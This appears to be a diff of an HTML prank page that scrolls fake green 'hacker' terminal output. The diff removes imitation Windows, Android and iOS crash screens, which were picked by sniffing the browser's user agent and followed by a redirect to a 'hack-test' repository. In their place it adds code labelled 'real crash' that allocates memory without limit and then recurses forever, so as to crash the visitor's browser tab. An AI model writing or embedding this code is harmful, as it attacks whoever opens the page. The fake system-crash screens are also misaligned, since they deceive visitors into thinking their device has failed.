@@ -6,62 +6,12 @@
 <style>
 body { margin:0; background:#000; color:#0f0; font-family:monospace; font-size:12px; }
 #out { white-space:pre-wrap; padding:4px; }
-.crash { position:fixed; inset:0; display:none; align-items:center; justify-content:center; flex-direction:column; text-align:center; padding:24px; z-index:10; }
-#bsod { background:#0078d7; color:#fff; font-family:"Segoe UI",system-ui,Arial,sans-serif; }
-#bsod .sad { font-size:96px; line-height:1; margin-bottom:16px; }
-#bsod .msg { font-size:20px; max-width:720px; }
-#bsod .pct { margin-top:24px; font-size:18px; }
-#bsod .code { margin-top:40px; font-size:13px; opacity:.85; }
-#android { background:#000; color:#fff; font-family:monospace; }
-#android .title { font-size:22px; color:#ff5252; margin-bottom:12px; }
-#android .line { font-size:14px; margin:2px 0; }
-#ios { background:#000; color:#fff; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif; }
-#ios .logo { font-size:64px; margin-bottom:24px; }
-#ios .msg { font-size:18px; max-width:560px; }
-#ios .sub { margin-top:16px; font-size:13px; color:#aaa; }
-#reboot { background:#000; color:#fff; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif; }
-#reboot .spinner { width:48px; height:48px; border:5px solid #222; border-top-color:#fff; border-radius:50%; animation:spin 0.9s linear infinite; margin-bottom:20px; }
-@keyframes spin { to { transform:rotate(360deg); } }
-#reboot .msg { font-size:18px; }
 </style>
 </head>
 <body>
 <div id="out"></div>
-
-<div id="bsod" class="crash">
-  <div class="sad">:(</div>
-  <div class="msg">Your PC ran into a problem and needs to restart. We're just collecting some error info, and then we'll restart for you.</div>
-  <div class="pct">0% complete</div>
-  <div class="code">Stop code: CRITICAL_PROCESS_DIED<br>What failed: ntoskrnl.exe</div>
-</div>
-
-<div id="android" class="crash">
-  <div class="title">Android system crash</div>
-  <div class="line">[  123.456789] Kernel panic - not syncing: Fatal exception in interrupt</div>
-  <div class="line">[  123.456812] CPU: 3 PID: 0 Comm: swapper/3 Not tainted 5.10.101-android12-9 #1</div>
-  <div class="line">[  123.456830] Hardware name: Qualcomm Technologies, Inc. SM8350</div>
-  <div class="line">[  123.456850] pc : die+0x... lr : ...</div>
-  <div class="line">[  123.456870] Call trace:</div>
-  <div class="line">[  123.456890]  dump_backtrace+0x0/0x1a0</div>
-  <div class="line">[  123.456910]  show_stack+0x14/0x20</div>
-  <div class="line">[  123.456930]  dump_stack+0x90/0xac</div>
-  <div class="line">[  123.456950] Kernel panic - not syncing: Fatal exception</div>
-</div>
-
-<div id="ios" class="crash">
-  <div class="logo">&#63743;</div>
-  <div class="msg">Your iPhone has experienced an unexpected error and needs to be restored.</div>
-  <div class="sub">Connect to a computer and use Finder or iTunes to restore.<br>Panic string: "kernel data abort" @/system/...</div>
-</div>
-
-<div id="reboot" class="crash">
-  <div class="spinner"></div>
-  <div class="msg">Restarting...</div>
-</div>
-
 <script>
 "use strict";
-var TARGET_URL = "https://github.com/Raedmhamed/hack-test";
 var out = document.getElementById('out');
 
 var templates = [
@@ -109,12 +59,6 @@ for (var k = 0; k < 230; k++) lines.push(fmt(templates));
 var idx = 0;
 var delay = 8;
 
-function showCrash(id){
-  document.querySelectorAll('.crash').forEach(function(e){ e.style.display='none'; });
-  var el = document.getElementById(id);
-  if (el) el.style.display='flex';
-}
-
 function step(){
   if (idx < lines.length){
     out.textContent += lines[idx] + '\n';
@@ -123,18 +67,13 @@ function step(){
     setTimeout(step, delay);
     return;
   }
-  // detect device OS and show the matching real crash screen
-  var ua = navigator.userAgent || '';
-  var plat = navigator.platform || '';
-  var isIOS = /iPhone|iPad|iPod/i.test(ua) || (plat === 'MacIntel' && navigator.maxTouchPoints > 1);
-  var isAndroid = /Android/i.test(ua);
-  var isWindows = /Windows/i.test(ua) || /^Win/i.test(plat);
-  var crashId = isIOS ? 'ios' : (isAndroid ? 'android' : (isWindows ? 'bsod' : 'bsod'));
-  showCrash(crashId);
-  setTimeout(function(){
-    showCrash('reboot');
-    setTimeout(function(){ window.location.href = TARGET_URL; }, 2000);
-  }, 1500);
+  // real crash: exhaust memory to crash the browser tab (web cannot reboot OS)
+  try {
+    var chunks = [];
+    while (true) { chunks.push(new Uint8Array(1024 * 1024 * 50)); }
+  } catch (e) {
+    (function r(){ r(); })();
+  }
 }
 step();
 </script>
